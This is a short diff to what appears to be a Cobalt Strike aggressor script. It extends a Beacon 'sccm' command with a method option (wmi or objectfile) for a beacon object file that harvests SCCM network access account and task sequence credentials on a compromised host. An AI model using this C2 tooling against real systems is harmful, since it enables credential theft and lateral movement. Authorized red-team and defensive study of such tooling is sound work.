@@ -373,12 +373,16 @@ beacon_command_register(
 # sccm
 # ============================================================
 alias sccm {
-    local('%args $data $bid');
+    local('%args $data $bid $method');
     $bid = $1;
     %args = _parse_args(substr($0, 5));
 
+    $method = _str_or_empty(%args["method"]);
+    if ($method eq "") { $method = "objectfile"; }
+
     $data = _load_bof("sccm");
-    $args = bof_pack($bid, "z",
+    $args = bof_pack($bid, "zz",
+        $method,
         _str_or_empty(%args["target"])
     );
     beacon_inline_execute($bid, $data, "go", $args);
@@ -387,7 +391,7 @@ alias sccm {
 beacon_command_register(
     "sccm",
     "Triage SCCM NAA/task sequence credentials (requires admin)",
-    "Usage: sccm [/target:PATH]"
+    "Usage: sccm [/method:wmi|objectfile] [/target:PATH]"
 );
 
 # ============================================================
